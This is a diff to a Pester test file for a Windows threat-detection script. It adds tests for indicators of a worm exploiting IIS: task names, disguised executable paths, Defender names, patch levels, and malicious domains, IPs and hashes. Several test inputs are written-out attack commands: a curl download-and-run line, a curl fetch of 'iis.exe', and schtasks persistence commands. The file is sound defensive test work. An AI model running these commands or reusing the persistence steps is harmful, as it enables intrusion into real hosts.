@@ -4203,10 +4203,11 @@ Describe 'Host signs from first-hand reports read on 15 December 2026' {
     It 'looks on disk for every drop-path rule, not only in the name test' {
         $m = [regex]::Match($Source, '(?s)\$dropGlobs = (.+?)\r?\nforeach ')
         $m.Success | Should -BeTrue
-        $globs = [regex]::Matches($m.Groups[1].Value, '"([^"]+)"') | ForEach-Object { $_.Groups[1].Value.Replace('$env:ProgramData', 'C:\ProgramData').Replace('$env:windir', 'C:\Windows') }
+        $globs = [regex]::Matches($m.Groups[1].Value, '"([^"]+)"') | ForEach-Object { $_.Groups[1].Value.Replace('$env:ProgramData', 'C:\ProgramData').Replace('$env:windir', 'C:\Windows').Replace('$env:SystemDrive', 'C:') }
         $examples = 'C:\ProgramData\DeviceHealth_0123456789', 'C:\Windows\SystemTemp\nemesis_url', 'C:\Windows\Temp\H_012abc',
             'C:\ProgramData\Microsoft\Windows\Caches\0123456789abcdef0123456789abcdef\pythonw.exe', 'C:\ProgramData\svcd\svcd.exe',
-            'C:\ProgramData\windows-check-tools.exe', 'C:\ProgramData\wmca-1a2b3c4d'
+            'C:\ProgramData\windows-check-tools.exe', 'C:\ProgramData\wmca-1a2b3c4d', 'C:\Windows\Microsoft.NET\Framework\v3.5\dllhost.exe',
+            'C:\ProgramData\Microsoft\Windows\fontdrvhost.exe', 'C:\Windows\Temp\nm'
         foreach ($r in $DropPathRules) {
             $ex = @($examples | Where-Object { $_ -match $r.Rx })
             $ex.Count | Should -BeGreaterThan 0 -Because "the rule $($r.Note) needs an example path here"
@@ -4225,5 +4226,196 @@ Describe 'Host signs from first-hand reports read on 15 December 2026' {
         $r = Get-DropArtifact $Path
         [bool]$r | Should -Be $Hit
         if ($Hit) { $r.Sev | Should -Be 'Medium' }
+    }
+}
+
+Describe 'Release 2.12.0: the Autohunt worm, IIS2Bleed and other first-hand reports' {
+    It 'rates the task <Name> as <Sev>' -ForEach @(
+        @{ Name = '\WinDefUpd'; Sev = 'High' }          # Microsoft, Beazley: the worm, every 30 minutes as SYSTEM
+        @{ Name = '\WinDefUpdBoot'; Sev = 'High' }
+        @{ Name = '\.NET Framework NGEN v3.5.30729.5420 HourlyUpdate dllhost.exe'; Sev = 'Medium' }   # Beazley
+        @{ Name = '\WinUpdateZUJS3'; Sev = 'Medium' }   # FleetAgent V8, a random suffix (Field Effect cites others)
+        @{ Name = '\WinComponentJVHZF'; Sev = 'Medium' }
+        @{ Name = '\Microsoft\Windows\fontdrvhost'; Sev = 'Medium' }   # Fortgale, iis2shell
+    ) {
+        Get-IocTaskSeverity $Name | Should -Be $Sev
+    }
+    It 'does not take the task name <Name> for one of them' -ForEach @(
+        @{ Name = '\WinDefUpdater' }
+        @{ Name = '\Vendor HourlyUpdate' }
+        @{ Name = '\HourlyUpdate' }
+        @{ Name = '\WinUpdateCheck' }
+        @{ Name = '\WinUpdatecheck' }
+        @{ Name = '\WinComponentService' }
+        @{ Name = '\Vendor\fontdrvhost' }
+    ) {
+        Get-IocTaskSeverity $Name | Should -BeNullOrEmpty
+    }
+    It 'recognises a FleetAgent name with a random suffix: <Name> is <Hit>' -ForEach @(
+        @{ Name = 'WinUpdateE7RH'; Hit = $true }
+        @{ Name = 'WinComponentJVHZF'; Hit = $true }
+        @{ Name = 'WinUpdate'; Hit = $false }
+        @{ Name = 'WinUpdateTool'; Hit = $false }
+        @{ Name = 'WINUPDATEE7RH'; Hit = $false }
+    ) {
+        Test-FleetAgentName $Name | Should -Be $Hit
+    }
+    It 'finds a Windows program name outside the system folders: <Text>' -ForEach @(
+        @{ Text = 'C:\Users\Public\MicrosoftEdgeUpdate\dllhost.exe'; Want = 'C:\Users\Public\MicrosoftEdgeUpdate\dllhost.exe' }
+        @{ Text = 'cmd /c curl -s -o C:\Windows\Microsoft.NET\Framework\v3.5\dllhost.exe ftp://x&C:\Windows\Microsoft.NET\Framework\v3.5\dllhost.exe'; Want = 'C:\Windows\Microsoft.NET\Framework\v3.5\dllhost.exe' }
+        @{ Text = '"C:\ProgramData\Microsoft\Windows\fontdrvhost.exe" --supervise'; Want = 'C:\ProgramData\Microsoft\Windows\fontdrvhost.exe' }
+        @{ Text = '%APPDATA%\Microsoft\Windows\fontdrvhost.exe'; Want = '%APPDATA%\Microsoft\Windows\fontdrvhost.exe' }
+        @{ Text = 'C:\Windows\System32\cmd.exe /c C:\Temp\dllhost.exe'; Want = 'C:\Temp\dllhost.exe' }
+        @{ Text = 'C:\Windows\System32\dllhost.exe /Processid:{AB8902B4-09CA-4BB6-B78D-A8F59079A8D5}'; Want = $null }
+        @{ Text = 'C:\WINDOWS\SysWOW64\DllHost.exe'; Want = $null }
+        @{ Text = '%SystemRoot%\system32\fontdrvhost.exe'; Want = $null }
+        @{ Text = '%windir%\System32\dllhost.exe /Processid:{0}'; Want = $null }
+        @{ Text = 'C:\Windows\SyChpe32\dllhost.exe'; Want = $null }                       # Windows on ARM
+        @{ Text = 'C:\Windows\WinSxS\amd64_microsoft-windows-com-surrogate_31bf3856ad364e35_10.0.26100.1_none_0\dllhost.exe'; Want = $null }
+        @{ Text = '\\?\Volume{0}\Windows\System32\dllhost.exe'; Want = $null }            # a container's own Windows folder
+        @{ Text = 'D:\layers\1\Files\Windows\System32\fontdrvhost.exe'; Want = $null }
+        @{ Text = 'dllhost.exe /Processid:{0}'; Want = $null }                            # no folder: not known
+        @{ Text = 'C:\Tools\mydllhost.exe'; Want = $null }
+        @{ Text = ''; Want = $null }
+    ) {
+        Get-FakeSystemExe $Text | Should -Be $Want
+    }
+    It 'rates the running process name <Name> as <Sev>' -ForEach @(
+        @{ Name = 'sihosts.exe'; Sev = 'High' }          # ESET, Microsoft, Field Effect; the Windows file is sihost.exe
+        @{ Name = 'iisadmin.exe.exe'; Sev = 'High' }     # Microsoft: no Windows component has a double extension
+        @{ Name = 'iis.exe'; Sev = 'Medium' }
+        @{ Name = 'iisadmin.exe'; Sev = 'Medium' }
+        @{ Name = 'dll.exe'; Sev = 'Medium' }
+        @{ Name = 'sihost.exe'; Sev = $null }
+        @{ Name = 'iisexpress.exe'; Sev = $null }
+        @{ Name = 'inetinfo.exe'; Sev = $null }
+    ) {
+        Get-WormProcessSeverity $Name | Should -Be $Sev
+    }
+    It 'rates the Temp file <Name>: High <High>, Medium <Medium>' -ForEach @(
+        @{ Name = 'iis.exe'; High = $true; Medium = $false }          # Beazley: %TEMP%\iis.exe
+        @{ Name = 'iisadmin.exe'; High = $true; Medium = $false }
+        @{ Name = 'iisadmin.exe.exe'; High = $true; Medium = $false }
+        @{ Name = 'sihosts.exe'; High = $true; Medium = $false }
+        @{ Name = 'dllhost.exe'; High = $true; Medium = $false }
+        @{ Name = 'fontdrvhost.exe'; High = $true; Medium = $false }
+        @{ Name = 'i.bat'; High = $false; Medium = $true }            # Guardz
+        @{ Name = 'biont_status.log'; High = $false; Medium = $true } # Acronis TRU
+        @{ Name = 'hwa_status.log'; High = $false; Medium = $true }
+        @{ Name = 'iisexpress.exe'; High = $false; Medium = $false }
+        @{ Name = 'iis.exe.config'; High = $false; Medium = $false }
+        @{ Name = 'hi.bat'; High = $false; Medium = $false }
+        @{ Name = 'status.log'; High = $false; Medium = $false }
+    ) {
+        $Name -match $TempNameRegex | Should -Be $High
+        $Name -match $TempNameMediumRx | Should -Be $Medium
+    }
+    It 'knows the drop path <Path>: <Hit>' -ForEach @(
+        @{ Path = 'C:\Windows\Microsoft.NET\Framework\v3.5\dllhost.exe'; Hit = $true }
+        @{ Path = 'C:\Users\Public\MicrosoftEdgeUpdate\dllhost.exe'; Hit = $true }
+        @{ Path = 'C:\ProgramData\Microsoft\Windows\fontdrvhost.exe'; Hit = $true }
+        @{ Path = 'C:\Users\web\AppData\Roaming\Microsoft\Windows\fontdrvhost.exe'; Hit = $true }
+        @{ Path = 'C:\Windows\Temp\nm'; Hit = $true }
+        @{ Path = 'C:\Windows\System32\dllhost.exe'; Hit = $false }
+        @{ Path = 'C:\Windows\System32\fontdrvhost.exe'; Hit = $false }
+        @{ Path = 'C:\Windows\Temp\nmap'; Hit = $false }
+    ) {
+        $r = Get-DropArtifact $Path
+        [bool]$r | Should -Be $Hit
+        if ($Hit) { $r.Sev | Should -Be 'Medium' }
+    }
+    It 'rates the Defender name <Name> as <Sev> (<Label>)' -ForEach @(
+        @{ Name = 'Worm:Win32/IISNemes.A'; Sev = 'High'; Label = 'CVE-2026-142748' }
+        @{ Name = 'Exploit:Script/IISNemes.A!gen'; Sev = 'High'; Label = 'CVE-2026-142748' }
+        @{ Name = 'Trojan:Win64/Convagent.DA!MTB'; Sev = 'High'; Label = 'Autohunt' }
+        @{ Name = 'Trojan:Win64/Convagent.DB!MTB'; Sev = 'High'; Label = 'Autohunt' }
+        @{ Name = 'Exploit:Win32/IISAuthBypass.A'; Sev = 'Medium'; Label = 'IIS' }
+    ) {
+        $r = Get-DefenderNameRating $Name
+        $r.Sev | Should -Be $Sev
+        $r.Label | Should -Match ([regex]::Escape($Label))
+    }
+    It 'does not rate the rest of the Convagent family: <Name>' -ForEach @(
+        @{ Name = 'Trojan:Win32/Convagent.AB!MTB' }
+        @{ Name = 'Trojan:Win64/Convagent.DC!MTB' }
+    ) {
+        (Get-DefenderNameRating $Name).Label | Should -BeNullOrEmpty
+    }
+    It 'rates a Defender exclusion that fits the worm: <Path> is <Hit>' -ForEach @(
+        @{ Path = 'C:\Windows\Microsoft.NET\Framework\v3.5\dllhost.exe'; Hit = $true }
+        @{ Path = 'iis.exe'; Hit = $true }
+        @{ Path = 'C:\x\sihosts.exe'; Hit = $true }
+        @{ Path = 'C:\Windows\System32\dllhost.exe'; Hit = $false }   # vendors ask for this one (COM+ applications)
+        @{ Path = 'C:\Program Files\IIS Express\iisexpress.exe'; Hit = $false }
+    ) {
+        $Path -match $DefExclRx | Should -Be $Hit
+    }
+    It 'takes the worm command <Cmd> for an indicator: <Hit>' -ForEach @(
+        @{ Cmd = 'schtasks /create /tn WinDefUpd /sc minute /mo 30'; Hit = $true }
+        @{ Cmd = 'schtasks /run /tn WinDefUpdBoot'; Hit = $true }
+        @{ Cmd = 'C:\x\sihosts.exe'; Hit = $true }
+        @{ Cmd = 'curl http://host/sys/iis.exe'; Hit = $true }
+        @{ Cmd = 'C:\Windows\System32\sihost.exe'; Hit = $false }
+        @{ Cmd = 'C:\Vendor\WinDefUpdater.exe'; Hit = $false }
+    ) {
+        Test-CmdIoc $Cmd | Should -Be $Hit
+    }
+    It 'reports a start-option entry that stops a program: <Exe>, stack <Stack>, debugger <Dbg>' -ForEach @(
+        @{ Exe = 'Agent.exe'; Stack = -2004318072; Dbg = $null; Hit = $true }       # 0x88888888 as a signed number, the way PowerShell returns a DWORD
+        @{ Exe = 'Agent.exe'; Stack = [uint32]2290649224; Dbg = $null; Hit = $true }
+        @{ Exe = 'Agent.exe'; Stack = 67108864; Dbg = $null; Hit = $true }
+        @{ Exe = 'svchost.exe'; Stack = 32768; Dbg = $null; Hit = $false }          # in every Windows installation
+        @{ Exe = 'Agent.exe'; Stack = 1048576; Dbg = $null; Hit = $false }
+        @{ Exe = 'Agent.exe'; Stack = 'x'; Dbg = $null; Hit = $false }
+        @{ Exe = 'Agent.exe'; Stack = $null; Dbg = $null; Hit = $false }
+        @{ Exe = 'SynologyDrive.exe'; Stack = $null; Dbg = 'x.exe'; Hit = $true }
+        @{ Exe = 'VendorBackupAgent.exe'; Stack = $null; Dbg = 'x.exe'; Hit = $true }
+        @{ Exe = 'taskmgr.exe'; Stack = $null; Dbg = 'C:\Tools\procexp64.exe'; Hit = $false }   # Process Explorer does this
+    ) {
+        [bool](Get-StartBlock $Exe $Stack $Dbg) | Should -Be $Hit
+    }
+    It 'reports the request path <Url> (Field Effect): <Hit>' -ForEach @(
+        @{ Url = ' /__nm_0a1b2c3d_4e5f6071.aspz - '; Hit = $true }
+        @{ Url = ' /ClientWebServic/client.asmx - '; Hit = $true }
+        @{ Url = ' /ClientWebService/client.asmx - '; Hit = $false }
+        @{ Url = ' /__nm_test.aspx - '; Hit = $false }
+    ) {
+        $Url -match $LogPatterns['Exploit probe path (Field Effect)'].Rx | Should -Be $Hit
+    }
+    It 'says whether revision <Ubr> of build <Os> (server: <Server>) has the IIS2Bleed fix: <Has>' -ForEach @(
+        @{ Os = 26100; Server = $true;  Ubr = 33822; Has = 'lacks' }
+        @{ Os = 26100; Server = $true;  Ubr = 33917; Has = 'has' }     # December 8 hotpatch
+        @{ Os = 26100; Server = $true;  Ubr = 34029; Has = 'has' }     # December 8 update
+        @{ Os = 26200; Server = $false; Ubr = 10075; Has = 'lacks' }
+        @{ Os = 26200; Server = $false; Ubr = 10185; Has = 'has' }
+        @{ Os = 20348; Server = $true;  Ubr = 6015;  Has = 'lacks' }
+        @{ Os = 20348; Server = $true;  Ubr = 6016;  Has = 'has' }
+        @{ Os = 17763; Server = $true;  Ubr = 9622;  Has = 'lacks' }
+        @{ Os = 19045; Server = $false; Ubr = 7940;  Has = 'has' }
+        @{ Os = 28000; Server = $false; Ubr = 3778;  Has = 'lacks' }
+        @{ Os = 14393; Server = $true;  Ubr = 9000;  Has = 'none' }    # Server 2016: Microsoft lists no fix row
+    ) {
+        $r = Get-OsPatchRow $Os $Ubr (Get-FixedOsRevision $Os $Server)
+        $r.Severity | Should -Be 'Medium'   # none of these has the December 10 fix
+        switch ($Has) {
+            'lacks' { $r.Text | Should -BeLike '*also lacks the CVE-2026-145705 (IIS2Bleed) fix*exploit*' }
+            'has'   { $r.Text | Should -BeLike '*has the CVE-2026-145705 (IIS2Bleed) fix*'; $r.Text | Should -Not -BeLike '*lacks*' }
+            'none'  { $r.Text | Should -Not -BeLike '*145705*' }
+        }
+    }
+    It 'no longer says that IIS2Bleed is not exploited' {
+        foreach ($f in 'README.md', 'docs\IOCS.md') {
+            $t = Get-Content -LiteralPath (Join-Path $PSScriptRoot "..\$f") -Raw -Encoding UTF8
+            $t | Should -Not -Match 'MSRC: not exploited|still says it is not exploited' -Because $f
+        }
+    }
+    It 'lists the worm of Microsoft''s update of 15 December' {
+        foreach ($d in 'i.vietnam852.com', 'site.jiancai008.com', 'i.jiancai008.com', 'i.zhzy999.net', 'x.trustx.cc') { $IocDomains | Should -Contain $d }
+        foreach ($ip in '103.169.206.73', '177.104.169.18') { $IocIPs | Should -Contain $ip; $SharedInfraIPs | Should -Not -Contain $ip }
+        foreach ($h in '3915ffe2f8f9bf922b3c2932bc36567d3502eb3d4ea39c6227ebb178715e5647', '9a58148e4e1c76300bfb963558d0c8a66bee0a7f8a724ec91b6b3b05c0081b83',
+            '31ded54b265bfca16fcf092de87066e39c57c492a80ad967b5d4cc21998c7ac3', '02c28d2dc4913434607a15947b93dc7c6185f7009f190bac8fc648e2d681fd41') { $IocHashes.ContainsKey($h) | Should -BeTrue -Because $h }
+    }
+    It 'does not list the legitimate services the worm uses' {
+        foreach ($d in 'ipdeny.com', 'www.ipdeny.com', 'api.ipify.org') { $IocDomains | Should -Not -Contain $d }
     }
 }
